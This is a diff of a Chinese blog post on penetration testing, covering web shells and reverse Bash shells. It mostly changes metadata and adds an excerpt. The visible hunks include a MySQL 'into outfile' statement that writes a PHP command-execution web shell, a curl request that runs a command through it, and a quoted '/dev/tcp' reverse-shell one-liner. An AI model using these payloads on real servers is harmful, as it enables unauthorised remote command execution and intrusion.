@@ -2,15 +2,14 @@
 title: 获取 WebShell 和反弹 Bash
 date: 2021-04-28 22:23:26
 updated:
-category: [网络安全]
-tags: [nc, 渗透, Bash]
+category: [网络与安全]
+tags: [WebShell, 渗透测试, Bash, nc]
 mermaid:
 index_img: ../img/cover_reverse_shell.jpg
+excerpt: "整理反弹 Bash Shell 的常见实现方式，以及通过 MySQL secure_file_priv 与 general_log 写入 WebShell 的原理与权限限制分析。"
 ---
 
 旧文整理：WebShell（网络后门）通过 Web 服务器获取控制权限；反弹 Bash 通过主动连接攻击者的主机来建立一个交互式的 Shell 会话。
-
-<!--more -->
 
 ## 反弹 BASH
 
@@ -87,9 +86,11 @@ select group_concat (user,0x3a,file_priv) from mysql.user;
 select "<?php @system ($_GET ['cmd']);?>" into outfile '/srv/http/houmen.php';
 ```
 
-接下来就可以利用这个文件为所欲为啦
+接下来就可以通过 Web 请求执行系统命令，例如：
 
-![](https://cdn.jsdelivr.net/gh/yangchaohe/yangchaohe.github.io@static/../img/article/2021/webshell.jpg)
+```bash
+curl "http://<target>/houmen.php?cmd=id"
+```
 
 ### 利用 general_log
 
@@ -144,5 +145,4 @@ Time                Id Command  Argument
 
 ## 参考
 
-- [常见数据库写入 Webshell 汇总](https://www.ascotbe.com/2020/07/21/DatabaseWriteWebshell/#post-comment)
 - [bash -i >& /dev/tcp/localhost/8080 0>&1 的含义](https://becivells.github.io/2019/01/bash_i_dev_tcp/)
